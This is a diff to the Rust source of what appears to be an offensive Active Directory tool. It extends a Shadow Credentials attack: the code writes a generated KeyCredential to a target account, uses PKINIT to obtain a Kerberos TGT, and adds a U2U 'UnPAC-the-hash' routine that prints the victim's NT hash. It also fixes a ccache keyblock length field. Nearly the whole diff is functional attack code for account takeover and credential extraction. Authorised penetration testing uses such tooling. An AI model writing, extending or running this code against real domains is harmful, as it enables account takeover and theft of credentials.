@@ -337,6 +337,9 @@ async fn add_shadow_credentials(
 ) -> anyhow::Result<()> {
     use crate::network::kerberos::keycredential::KeyCredential;
 
+    let domain = conn.conf.domain.clone();
+    let dc_ip = conn.conf.dc_ip.clone();
+    let host = conn.conf.host.clone();
     let ldap = conn.ldap().await?;
 
     // Resolve target DN and sAMAccountName
@@ -367,8 +370,8 @@ async fn add_shadow_credentials(
         }
     };
 
-    // Generate KeyCredential
-    let cred = KeyCredential::generate(&sam)
+    // Generate KeyCredential (need domain for UPN in cert SAN)
+    let cred = KeyCredential::generate(&sam, &domain)
         .map_err(|e| anyhow::anyhow!("KeyCredential generation failed: {}", e))?;
 
     println!(
@@ -416,8 +419,7 @@ async fn add_shadow_credentials(
         println!("Private key: {}", key_path);
     } else {
         // Try PKINIT to get TGT + NT hash
-        let kdc_ip = if conn.conf.dc_ip.is_empty() { conn.conf.host.clone() } else { conn.conf.dc_ip.clone() };
-        let domain = conn.conf.domain.clone();
+        let kdc_ip = if dc_ip.is_empty() { host.clone() } else { dc_ip.clone() };
 
         println!("Attempting PKINIT with generated certificate...");
         match crate::network::kerberos::pkinit::get_tgt_pkinit(
@@ -429,7 +431,7 @@ async fn add_shadow_credentials(
         )
         .await
         {
-            Ok((tgt, _truncated_key, nt_creds)) => {
+            Ok((tgt, truncated_key, _)) => {
                 // Save ccache
                 let ccache_path = format!("{}.ccache", base_path);
                 if let Err(e) = save_tgt_ccache(&tgt, &sam, &domain, &ccache_path) {
@@ -438,17 +440,34 @@ async fn add_shadow_credentials(
                     println!("TGT saved: {}", ccache_path);
                 }
 
-                // Print NT hash if extracted
-                if let Some(creds) = nt_creds {
-                    for (cred_type, hash) in &creds {
-                        println!("{}: {}", cred_type, hash);
+                // U2U to extract NT hash (UnPAC-the-hash)
+                match crate::network::kerberos::pkinit::u2u_get_nt_hash(
+                    &tgt,
+                    &truncated_key,
+                    &sam,
+                    &kdc_ip,
+                )
+                .await
+                {
+                    Ok(creds) if !creds.is_empty() => {
+                        for (cred_type, hash) in &creds {
+                            println!("{} hash for {}: {}", cred_type, sam, hash);
+                        }
                     }
-                } else {
-                    println!("NT hash extraction requires U2U — save PFX for manual extraction");
-                    let pfx_path = cred
-                        .save_pfx(&base_path)
-                        .map_err(|e| anyhow::anyhow!("{}", e))?;
-                    println!("PFX saved: {}", pfx_path);
+                    Ok(_) => {
+                        println!("No NT hash in PAC — PFX saved for manual extraction");
+                        let pfx_path = cred
+                            .save_pfx(&base_path)
+                            .map_err(|e| anyhow::anyhow!("{}", e))?;
+                        println!("PFX saved: {}", pfx_path);
+                    }
+                    Err(e) => {
+                        eprintln!("U2U NT hash extraction failed: {}", e);
+                        let pfx_path = cred
+                            .save_pfx(&base_path)
+                            .map_err(|e| anyhow::anyhow!("{}", e))?;
+                        println!("PFX saved: {}", pfx_path);
+                    }
                 }
             }
             Err(e) => {
@@ -501,10 +520,10 @@ fn save_tgt_ccache(
     // server principal (krbtgt/REALM@REALM)
     write_ccache_principal(&mut out, 2, &realm, &["krbtgt", &realm]);
 
-    // keyblock
+    // keyblock: enctype(u16) + data_len(u32) + data
     let etype_u16 = tgt.session_key.enctype as u16;
     out.extend_from_slice(&etype_u16.to_be_bytes());
-    out.extend_from_slice(&(tgt.session_key.contents.len() as u16).to_be_bytes());
+    out.extend_from_slice(&(tgt.session_key.contents.len() as u32).to_be_bytes());
     out.extend_from_slice(&tgt.session_key.contents);
 
     // authtime, starttime, endtime, renew_till (all as Unix timestamps)
